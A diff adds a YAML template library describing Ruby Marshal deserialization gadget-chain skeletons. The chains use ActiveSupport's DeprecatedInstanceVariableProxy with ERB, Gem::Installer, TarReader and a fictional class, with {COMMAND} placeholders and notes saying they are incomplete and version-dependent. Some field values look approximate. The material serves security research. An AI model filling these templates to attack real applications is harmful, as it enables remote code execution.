@@ -1,0 +1,129 @@
+format: ruby
+format_version: "4.8"
+templates:
+  - id: ruby-activesupport-deprecated-proxy
+    name: ActiveSupport DeprecatedInstanceVariableProxy
+    category: skeleton
+    framework: Rails / ActiveSupport
+    version: "历史 ActiveSupport 版本（具体版本需自行确认，较新版本已调整）"
+    magic: [marshal_load, method_missing]
+    placeholders: ["{TARGET_CLASS}", "{COMMAND}"]
+    refs:
+      - "https://github.com/rails/rails"
+    description: >-
+      ActiveSupport::Deprecation::DeprecatedInstanceVariableProxy 在 marshal_load 时把调用转发给目标对象，
+      常见研究组合是 ERB 等会求值的目标。类与实例变量随 Rails 版本变化，本模板只作骨架。
+    notes: 需要目标应用加载 ActiveSupport 且版本匹配；非通用 RCE。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "ActiveSupport::Deprecation::DeprecatedInstanceVariableProxy"
+        props:
+          - name: instance
+            ref: obj2
+          - name: method
+            kind: string
+            value: "result"
+          - name: var
+            kind: string
+            value: "@result"
+      - id: obj2
+        class: "ERB"
+        props:
+          - name: src
+            kind: string
+            value: "ERB.new(\"{COMMAND}\").result"
+          - name: filename
+            kind: string
+            value: "{TARGET_CLASS}"
+
+  - id: ruby-erb-result
+    name: ERB#result 求值骨架
+    category: skeleton
+    framework: Ruby 标准库 ERB
+    version: "Ruby 2.x/3.x"
+    magic: [result]
+    placeholders: ["{TEMPLATE}"]
+    refs:
+      - "https://docs.ruby-lang.org/en/master/ERB.html"
+    description: ERB 对象自身不会在 Marshal.load 时自动求值；需要上层对象在反序列化后调用 result。此处只展示 ERB 实例变量。
+    notes: 仅作为组合组件，需与能触发 result 的代理/回调类组合。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "ERB"
+        props:
+          - name: src
+            kind: string
+            value: "{TEMPLATE}"
+          - name: filename
+            kind: string
+            value: "(erb)"
+
+  - id: ruby-gem-installer
+    name: Gem::Installer 骨架
+    category: skeleton
+    framework: RubyGems
+    version: "RubyGems 历史版本（行为随版本变化）"
+    magic: [marshal_load, _load]
+    placeholders: ["{GEM_HOME}", "{COMMAND}"]
+    refs:
+      - "https://github.com/rubygems/rubygems"
+    description: 与 RubyGems 安装器相关的 marshal_load/_load 历史研究链骨架；实际字段、版本依赖很强，不保证可触发。
+    notes: 仅用于学习 Ruby Marshal 对象图与 marshal_load 入口，不构成可用利用链。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "Gem::Installer"
+        props:
+          - name: gem_home
+            kind: string
+            value: "{GEM_HOME}"
+          - name: options
+            kind: map
+            value:
+              wrappers: true
+              command: "{COMMAND}"
+
+  - id: ruby-tarreader
+    name: Gem::Package::TarReader 骨架
+    category: skeleton
+    framework: RubyGems
+    version: "RubyGems 历史版本"
+    magic: [each, _load]
+    placeholders: ["{PAYLOAD}"]
+    refs:
+      - "https://github.com/rubygems/rubygems"
+    description: TarReader 常见于文件处理类研究；反序列化本身通常需要上层调用 each/read，本模板仅展示结构。
+    notes: 非独立触发链。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "Gem::Package::TarReader"
+        props:
+          - name: io
+            kind: string
+            value: "{PAYLOAD}"
+
+  - id: ruby-generic-marshal-load
+    name: 通用 marshal_load 触发骨架
+    category: skeleton
+    framework: 教学示例（非真实框架）
+    version: "通用骨架"
+    magic: [marshal_load, _load]
+    placeholders: ["{COMMAND}"]
+    refs:
+      - "https://docs.ruby-lang.org/en/master/Marshal.html"
+    description: 教学类 Gadget::MarshalLoad 演示“属性 → marshal_load 时读取”的对象图；不是真实存在的类。
+    notes: 将类名与属性替换为目标应用中实现了 marshal_load 的真实类。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "Gadget::MarshalLoad"
+        props:
+          - name: command
+            kind: string
+            value: "{COMMAND}"
+          - name: enabled
+            kind: bool
+            value: true
